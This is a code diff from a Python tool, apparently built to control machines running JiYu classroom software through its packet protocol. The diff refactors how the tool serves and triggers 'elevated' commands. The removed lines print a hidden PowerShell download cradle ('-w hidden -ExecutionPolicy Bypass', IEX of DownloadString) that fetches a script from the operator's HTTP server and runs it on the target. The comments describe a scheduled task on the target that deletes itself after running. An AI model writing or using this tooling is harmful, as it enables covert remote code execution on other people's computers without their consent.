@@ -15,7 +15,12 @@ from base64 import b64encode
 from threading import Lock
 
 from NeoJiYuTrainer.Packets.Codec import pkg_sendlist
-from NeoJiYuTrainer.Shared.HttpServer import ScriptHttpServer
+from NeoJiYuTrainer.Shared.HttpServer import (
+    ScriptHttpServer,
+    get_hosted_server,
+    powershell_download_command,
+    wait_for_hosted_server,
+)
 from NeoJiYuTrainer.System.Net.Local import detect_local_ip
 
 # 任务名固定，同一台目标上重复执行只留一个任务，跑完即删。
@@ -143,15 +148,12 @@ def _running_server(target, command):
         ElevatedServer: 已启动的服务。
     """
     host = detect_local_ip(target)
-    with _SERVER_LOCK:
-        _SERVERS[:] = [item for item in _SERVERS if not item.closed]
-        for item in _SERVERS:
-            if item.host == host and item.command == command:
-                return item
-        server = ElevatedServer(host, command)
-        server.start()
-        _SERVERS.append(server)
-        return server
+    return get_hosted_server(
+        _SERVERS,
+        _SERVER_LOCK,
+        lambda item: item.host == host and item.command == command,
+        lambda: ElevatedServer(host, command),
+    )
 
 
 def elevated_command(target, command):
@@ -164,11 +166,7 @@ def elevated_command(target, command):
     Returns:
         str: 一条可以直接走远程命令通道的命令。
     """
-    url = _running_server(target, command).url
-    return (
-        "powershell -w hidden -ExecutionPolicy Bypass -c "
-        "\"IEX((New-Object Net.WebClient).DownloadString('%s'))\"" % url
-    )
+    return powershell_download_command(_running_server(target, command).url)
 
 
 def elevated_packets(target, command):
@@ -206,6 +204,4 @@ def wait_for_elevated(timeout=WAIT_SECONDS, expected=1):
     Returns:
         bool: 目标已取回脚本时为 True。
     """
-    with _SERVER_LOCK:
-        server = next((item for item in reversed(_SERVERS) if not item.closed), None)
-    return server is not None and server.wait(timeout, expected)
+    return wait_for_hosted_server(_SERVERS, _SERVER_LOCK, timeout, expected)
